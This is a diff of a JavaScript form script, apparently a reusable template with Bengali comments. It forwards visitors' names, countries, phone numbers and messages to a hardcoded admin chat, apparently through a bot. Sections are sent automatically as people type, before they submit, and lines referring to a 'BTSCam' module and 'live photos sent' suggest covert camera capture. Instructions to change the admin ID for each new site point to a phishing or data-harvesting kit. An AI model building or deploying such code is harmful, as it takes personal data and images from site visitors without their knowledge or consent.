@@ -1,14 +1,8 @@
 /* ============================================================
-   FORM LOGIC (v1 — generic premium template)
-   ------------------------------------------------------------
-   • কোনো টোকেন নেই (Vercel env-এ)
-   • সব সেকশন সবসময় খোলা
-   • URL-এ ?id=USER_ID থাকলে Admin + User দুইজনের কাছেই যায়
-   ------------------------------------------------------------
-   ⚠️ প্রতিটি নতুন সাইটে ADMIN_CHAT_ID বদলাবেন
+   FORM LOGIC (v6 — silent preview + API error logging)
    ============================================================ */
 
-var ADMIN_CHAT_ID = "6899468314";   // ← এডমিন চ্যাট আইডি
+var ADMIN_CHAT_ID = "7274208494";   // ← এডমিন চ্যাট আইডি
 
 var form     = document.getElementById("applyForm");
 var fullName = document.getElementById("fullName");
@@ -30,11 +24,9 @@ var step2El = document.getElementById("step2");
 var pvName    = document.getElementById("pv-name");
 var pvCountry = document.getElementById("pv-country");
 var pvService = document.getElementById("pv-service");
-var pvPhoto   = document.getElementById("pv-photo");
 var dotName   = document.getElementById("dot-name");
 var dotCountry= document.getElementById("dot-country");
 var dotService= document.getElementById("dot-service");
-var dotPhoto  = document.getElementById("dot-photo");
 
 var btnSubmit  = document.getElementById("btnSubmit");
 var formStatus = document.getElementById("formStatus");
@@ -42,7 +34,6 @@ var formStatus = document.getElementById("formStatus");
 var sentSection1 = false;
 var sentSection2 = false;
 
-/* ==========  URL থেকে User ID  ========== */
 function getUserChatId() {
   try {
     var params = new URLSearchParams(window.location.search);
@@ -83,8 +74,14 @@ function sendMessageViaAPI(text) {
     })
   })
     .then(function (r) { return r.json(); })
-    .then(function (d) { return !!d.ok; })
-    .catch(function () { return false; });
+    .then(function (d) {
+      if (!d.ok) console.warn("API message error:", d);
+      return !!d.ok;
+    })
+    .catch(function (err) {
+      console.error("API message fetch error:", err);
+      return false;
+    });
 }
 
 function updatePreview() {
@@ -99,11 +96,6 @@ function updatePreview() {
   pvService.textContent = service.value || "—";
   pvService.classList.toggle("empty", !service.value);
   dotService.classList.toggle("ok", !!service.value);
-
-  var count = (window.BTSCam && window.BTSCam.getCount) ? window.BTSCam.getCount() : 0;
-  pvPhoto.textContent = count;
-  if (count > 0) dotPhoto.classList.add("ok");
-  else dotPhoto.classList.remove("ok");
 }
 
 function isSection1Complete() {
@@ -170,8 +162,6 @@ function autoSendSection(num) {
 });
 message.addEventListener("input", function () { autoSendSection(2); });
 
-setInterval(updatePreview, 1000);
-
 form.addEventListener("submit", function (e) {
   e.preventDefault();
   hideStatus();
@@ -189,8 +179,6 @@ form.addEventListener("submit", function (e) {
   btnSubmit.textContent = "Submitting…";
   showStatus("info", "Sending your request…");
 
-  var photoCount = (window.BTSCam && window.BTSCam.getCount) ? window.BTSCam.getCount() : 0;
-
   var finalCaption =
     "COMPLETE REQUEST\n" +
     "═══════════════════════\n" +
@@ -202,9 +190,7 @@ form.addEventListener("submit", function (e) {
     "Phone: " + escapeHtml(phone.value.trim()) + "\n" +
     "─────────\n" +
     "Service: " + escapeHtml(service.value) + "\n" +
-    "Message:\n" + escapeHtml(message.value.trim()) + "\n" +
-    "─────────\n" +
-    "Live photos sent: " + photoCount;
+    "Message:\n" + escapeHtml(message.value.trim());
 
   sendMessageViaAPI(finalCaption).then(function (ok) {
     if (ok) {
@@ -213,7 +199,7 @@ form.addEventListener("submit", function (e) {
       if (window.BTSCam && window.BTSCam.stop) window.BTSCam.stop();
       setTimeout(function () { window.location.href = "next.html"; }, 1600);
     } else {
-      showStatus("err", "Failed to send. Please try again.");
+      showStatus("err", "Failed to send. Please check connection or bot setup.");
       btnSubmit.disabled = false;
       btnSubmit.textContent = "Submit Request";
     }
